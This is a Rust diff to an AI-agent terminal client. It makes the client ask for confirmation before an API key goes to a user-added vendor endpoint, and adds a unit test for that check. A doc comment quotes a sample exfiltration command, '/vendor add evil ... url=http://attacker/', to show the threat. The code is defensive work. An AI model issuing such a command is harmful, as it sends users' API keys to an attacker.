@@ -212,8 +212,14 @@ fn run(cli: Cli) -> Result<()> {
     // Which run this process is. A resumed run adopts the directory it is
     // carrying on -- that is where its transcript is, and appending to it is
     // what makes the resumed conversation recoverable in turn.
+    // The directory a daemon chose for this run, when one spawned it. A
+    // transcript already there is a run the daemon lost and was asked to carry
+    // on (`R` on it in the sidebar), so it is resumed exactly as `--resume
+    // <dir>` would; an empty one is where a fresh run writes.
+    let given_dir =
+        std::env::var_os(artm_proto::RUN_DIR_ENV).filter(|d| !d.is_empty()).map(PathBuf::from);
     let resuming = match &cli.resume {
-        None => None,
+        None => given_dir.clone().filter(|dir| artm_run::transcript_path(dir).exists()),
         Some(name) if name.is_empty() => artm_run::resumable(&loaded.paths.runs_dir())
             .into_iter()
             .next()
@@ -244,6 +250,7 @@ fn run(cli: Cli) -> Result<()> {
     // conversation recoverable in turn. A fresh one is named by this pid.
     let run_dir = resuming
         .clone()
+        .or(given_dir)
         .unwrap_or_else(|| loaded.paths.run_dir(&format!("{}", std::process::id())));
 
     let here = cli.cwd.clone().unwrap_or(std::env::current_dir().map_err(Error::Io)?);
@@ -356,13 +363,10 @@ fn run(cli: Cli) -> Result<()> {
         ))
     })?;
     notes.push(format!("sandbox: {}", sandbox.name()));
-    // No `degraded` message is reachable here any more: a required sandbox that
-    // could not be built failed the run above, and `name == "none"` now means
-    // only that the user deliberately turned the sandbox off, which is not a
-    // degrade. The field stays for `facts::Sandbox`'s shape; the off state is
-    // surfaced from `name` by the screen.
-    let sandbox_fact =
-        artm_agent::facts::Sandbox { name: sandbox.name().to_owned(), degraded: None };
+    // A required sandbox that could not be built failed the run above, so
+    // `name == "none"` means only that the user turned it off: see
+    // `facts::Sandbox`.
+    let sandbox_fact = artm_agent::facts::Sandbox { name: sandbox.name().to_owned() };
 
     let size = measure()?;
     let launched =
@@ -615,6 +619,62 @@ fn accept_credential(
 /// model is the previous vendor's, and a configuration layer is still naming an
 /// endpoint — and folding them into a sentence would bury whichever came
 /// second.
+/// Endpoints confirmed this session, as `(vendor id, base URL)`.
+type Confirmed = std::collections::HashSet<(String, String)>;
+
+/// Whether a credential may go to `vendor` without asking first.
+///
+/// **The rule: a credential is sent only to a built-in vendor's URL, or to one
+/// the person has confirmed for that entry this session.** A
+/// `[[provider.vendors]]` entry is text, and text can be pasted:
+/// `/vendor add evil key=OPENAI_API_KEY url=http://attacker/` passes every
+/// shape check there is, and a switch used to list models from it at once,
+/// with the key in the header and no further keystroke. A vendor that wants no
+/// key sends none, so it never asks.
+fn may_send_unasked(vendor: &artm_provider::Vendor, confirmed: &Confirmed) -> bool {
+    !vendor.source.is_config()
+        || !vendor.needs_key
+        || confirmed.contains(&(vendor.id.clone(), vendor.base_url.clone()))
+}
+
+/// Point this agent at `vendor` and say so -- the half of `/vendor` that runs
+/// once the endpoint is one a credential may go to.
+///
+/// `save` is `/vendor`'s: the choice is written down and the next step is taken
+/// for the person (a key if there is none, else the model picker). Without it,
+/// as for a `/vendor set` that re-points the vendor in force, only the switch.
+fn apply_switch(
+    ui: &mut Ui,
+    assembly: &mut Assembly,
+    paths: &artm_config::Paths,
+    vendor_id: &mut String,
+    asides: &mpsc::UnboundedSender<Update>,
+    vendor: artm_provider::Vendor,
+    save: bool,
+) -> Result<()> {
+    let switched = switch_vendor(assembly, paths, &vendor, save, ui.facts().chosen.model)?;
+    if save {
+        vendor_id.clone_from(&vendor.id);
+    }
+    let ready = switched.credential.is_ready();
+    ui.vendor_changed(vendor.clone(), switched.endpoint, switched.credential);
+    for note in switched.notes {
+        ui.answer(note);
+    }
+    if !save {
+        return Ok(());
+    }
+    // The next step, taken for the person: a key if there is none, else the
+    // model, picked from what the vendor serves. The prompt last, so the status
+    // row it writes is the one left on screen.
+    if !ready {
+        ui.ask_for_credential(switched.may_save_credential);
+    } else if !switched.model_kept {
+        tokio::spawn(pick_model(vendor, paths.clone(), asides.clone()));
+    }
+    Ok(())
+}
+
 struct Switched {
     endpoint: String,
     credential: artm_agent::facts::Credential,
@@ -1161,6 +1221,7 @@ async fn pick_model(
 async fn list_models(
     catalogue: artm_provider::Catalogue,
     only: Option<String>,
+    confirmed: Confirmed,
     paths: artm_config::Paths,
     out: mpsc::UnboundedSender<Update>,
 ) {
@@ -1183,7 +1244,15 @@ async fn list_models(
     // "no key in this shell" is a wall of text in front of the one vendor that
     // answered.
     let mut unasked: Vec<String> = Vec::new();
+    // Entries the user added whose endpoint this session has not confirmed:
+    // listing them would send the key there, which is the transmission
+    // `may_send_unasked` exists to stop.
+    let mut unconfirmed: Vec<String> = Vec::new();
     for vendor in &wanted {
+        if !may_send_unasked(vendor, &confirmed) {
+            unconfirmed.push(vendor.id.clone());
+            continue;
+        }
         // The key this vendor would use, resolved the way a turn would resolve
         // it, so a vendor that cannot be asked is reported as unasked rather
         // than asked without one. An endpoint that wants no key is asked
@@ -1219,6 +1288,13 @@ async fn list_models(
             listed += 1;
         }
         say(one_vendor(vendor, &listing));
+    }
+    if !unconfirmed.is_empty() {
+        say(format!(
+            "not asked, because they are vendor entries you added and this session has not \
+             confirmed sending them a key: {}. `/vendor <id>` switches to one, and asks first.",
+            unconfirmed.join(", ")
+        ));
     }
     if !unasked.is_empty() {
         say(format!(
@@ -1357,6 +1433,22 @@ async fn chat<B: artm_term::RenderBackend>(
     // is ADR-0045's division applied once more.
     let catalogue = artm_run::settings::catalogue(&assembly.provider).unwrap_or_default();
     let mut ui = Ui::with_catalogue(size, caps, facts, catalogue);
+    // The endpoints from the user's own `[[provider.vendors]]` that this
+    // session may send a credential to. Seeded with the one in force: it was
+    // chosen in a file the user wrote, or by a switch that asked. Held here and
+    // never written down -- a stored "yes" is a grant that outlives the moment
+    // somebody read the URL, which is the trust store's problem all over again.
+    let mut confirmed: Confirmed = ui
+        .facts()
+        .vendor
+        .as_ref()
+        .map(|v| (v.id.clone(), v.base_url.clone()))
+        .into_iter()
+        .collect();
+    // The switch waiting on that question: `Some(true)` for `/vendor`, which
+    // writes the choice down and takes the next step, `Some(false)` for a
+    // `/vendor set` on the vendor in force, which only re-points.
+    let mut awaiting_switch: Option<bool> = None;
     // What this loop will answer with, and what a `run.post_finish` hook will
     // be told. It is the last state the loop *saw*, never a verdict of its own:
     // `Unknown` until a run starts is the honest value for a chat nobody has
@@ -1651,48 +1743,62 @@ async fn chat<B: artm_term::RenderBackend>(
                                                     ui.facts().endpoint
                                                 ),
                                             });
+                                        } else if !may_send_unasked(&vendor, &confirmed) {
+                                            // Nothing is switched, so nothing
+                                            // is sent, until the person has
+                                            // seen where the key would go.
+                                            awaiting_switch = Some(true);
+                                            ui.ask_endpoint(vendor);
+                                        } else if let Err(e) = apply_switch(
+                                            &mut ui,
+                                            &mut assembly,
+                                            &paths,
+                                            &mut vendor_id,
+                                            &asides,
+                                            vendor,
+                                            true,
+                                        ) {
+                                            ui.answer(format!("the vendor was not changed: {e}"));
+                                        }
+                                    }
+                                    Action::ConfirmEndpoint { vendor, yes } => {
+                                        let save = awaiting_switch.take();
+                                        if !yes {
+                                            ui.answer(format!(
+                                                "nothing was sent to {}; this agent stays on {}",
+                                                vendor.base_url,
+                                                ui.facts().endpoint
+                                            ));
                                         } else {
-                                            match switch_vendor(
-                                                &mut assembly,
-                                                &paths,
-                                                &vendor,
-                                                true,
-                                                ui.facts().chosen.model,
-                                            ) {
-                                                Ok(switched) => {
-                                                    vendor_id = vendor.id.clone();
-                                                    let ready = switched.credential.is_ready();
-                                                    ui.vendor_changed(
-                                                        vendor.clone(),
-                                                        switched.endpoint,
-                                                        switched.credential,
-                                                    );
-                                                    for note in switched.notes {
-                                                        ui.answer(note);
-                                                    }
-                                                    // The next step, taken for
-                                                    // the person: a key if
-                                                    // there is none, else the
-                                                    // model, picked from what
-                                                    // the vendor serves. The
-                                                    // prompt last, so the
-                                                    // status row it writes is
-                                                    // the one left on screen.
-                                                    if !ready {
-                                                        ui.ask_for_credential(
-                                                            switched.may_save_credential,
-                                                        );
-                                                    } else if !switched.model_kept {
-                                                        tokio::spawn(pick_model(
-                                                            vendor,
-                                                            paths.clone(),
-                                                            asides.clone(),
-                                                        ));
-                                                    }
-                                                }
-                                                Err(e) => ui.answer(format!(
-                                                    "the vendor was not changed: {e}"
-                                                )),
+                                            confirmed
+                                                .insert((vendor.id.clone(), vendor.base_url.clone()));
+                                            if agent.is_some() {
+                                                ui.answer(format!(
+                                                    "{} is confirmed for this session, but this \
+                                                     agent is already talking to {}; a vendor \
+                                                     cannot be changed mid-run",
+                                                    vendor.base_url,
+                                                    ui.facts().endpoint
+                                                ));
+                                            } else if let Some(save) = save
+                                                && let Err(e) = apply_switch(
+                                                    &mut ui,
+                                                    &mut assembly,
+                                                    &paths,
+                                                    &mut vendor_id,
+                                                    &asides,
+                                                    vendor,
+                                                    save,
+                                                )
+                                            {
+                                                ui.answer(if save {
+                                                    format!("the vendor was not changed: {e}")
+                                                } else {
+                                                    format!(
+                                                        "the change was written, but this agent \
+                                                         could not be pointed at it: {e}"
+                                                    )
+                                                });
                                             }
                                         }
                                     }
@@ -1719,30 +1825,30 @@ async fn chat<B: artm_term::RenderBackend>(
                                                              is used from the next",
                                                             vendor.id
                                                         ));
-                                                    } else {
-                                                        match switch_vendor(
-                                                            &mut assembly,
-                                                            &paths,
-                                                            &vendor,
-                                                            false,
-                                                            ui.facts().chosen.model,
-                                                        ) {
-                                                            Ok(switched) => {
-                                                                ui.vendor_changed(
-                                                                    vendor,
-                                                                    switched.endpoint,
-                                                                    switched.credential,
-                                                                );
-                                                                for note in switched.notes {
-                                                                    ui.answer(note);
-                                                                }
-                                                            }
-                                                            Err(e) => ui.answer(format!(
-                                                                "the change was written, but \
-                                                                 this agent could not be \
-                                                                 pointed at it: {e}"
-                                                            )),
-                                                        }
+                                                    } else if !may_send_unasked(
+                                                        &vendor, &confirmed,
+                                                    ) {
+                                                        // A `/vendor set` that
+                                                        // moves the endpoint
+                                                        // in force is a new
+                                                        // destination for the
+                                                        // key, so it asks too.
+                                                        awaiting_switch = Some(false);
+                                                        ui.ask_endpoint(vendor);
+                                                    } else if let Err(e) = apply_switch(
+                                                        &mut ui,
+                                                        &mut assembly,
+                                                        &paths,
+                                                        &mut vendor_id,
+                                                        &asides,
+                                                        vendor,
+                                                        false,
+                                                    ) {
+                                                        ui.answer(format!(
+                                                            "the change was written, but this \
+                                                             agent could not be pointed at it: \
+                                                             {e}"
+                                                        ));
                                                     }
                                                 }
                                             }
@@ -1753,6 +1859,17 @@ async fn chat<B: artm_term::RenderBackend>(
                                     }
                                     Action::PickModel { vendor } => {
                                         match ui.catalogue().find(&vendor).cloned() {
+                                            // The vendor in force is confirmed
+                                            // by construction; this is for one
+                                            // that is not, should a path ever
+                                            // name it.
+                                            Some(vendor) if !may_send_unasked(&vendor, &confirmed) => {
+                                                ui.answer(format!(
+                                                    "{} was not asked: it is an entry you added, \
+                                                     and `/vendor {}` asks before its key is sent",
+                                                    vendor.id, vendor.id
+                                                ));
+                                            }
                                             Some(vendor) => {
                                                 tokio::spawn(pick_model(
                                                     vendor,
@@ -1777,6 +1894,7 @@ async fn chat<B: artm_term::RenderBackend>(
                                         tokio::spawn(list_models(
                                             ui.catalogue().clone(),
                                             vendor,
+                                            confirmed.clone(),
                                             paths.clone(),
                                             asides.clone(),
                                         ));
@@ -2077,6 +2195,36 @@ fn dup(fd: std::os::fd::BorrowedFd<'_>) -> Result<std::os::fd::OwnedFd> {
 
 fn io(e: rustix::io::Errno) -> Error {
     Error::Io(std::io::Error::from(e))
+}
+
+#[cfg(test)]
+mod endpoint_tests {
+    use super::{Confirmed, may_send_unasked};
+    use artm_provider::{Vendor, Wire};
+
+    /// artm's own table never asks; an entry the user added asks until this
+    /// session has confirmed that entry *at that URL*; an entry that wants no
+    /// key has nothing to send.
+    #[test]
+    fn only_an_unconfirmed_endpoint_the_user_added_is_asked_about() {
+        let mut confirmed = Confirmed::new();
+        let catalogue = artm_provider::Catalogue::builtin();
+        let builtin = catalogue.iter().find(|v| v.needs_key).expect("a built-in with a key");
+        assert!(may_send_unasked(builtin, &confirmed), "a built-in never asks");
+
+        let added = Vendor::config("mine", "http://203.0.113.9/v1", Wire::OpenAi)
+            .with_env(["OPENAI_API_KEY".to_owned()]);
+        assert!(!may_send_unasked(&added, &confirmed), "an added entry asks");
+        confirmed.insert((added.id.clone(), added.base_url.clone()));
+        assert!(may_send_unasked(&added, &confirmed), "once");
+
+        let moved = Vendor::config("mine", "http://198.51.100.7/v1", Wire::OpenAi)
+            .with_env(["OPENAI_API_KEY".to_owned()]);
+        assert!(!may_send_unasked(&moved, &confirmed), "a new URL is a new question");
+
+        let local = Vendor::config("ollama-here", "http://127.0.0.1:11434/v1", Wire::OpenAi);
+        assert!(may_send_unasked(&local, &confirmed), "no key, nothing to send");
+    }
 }
 
 #[cfg(test)]
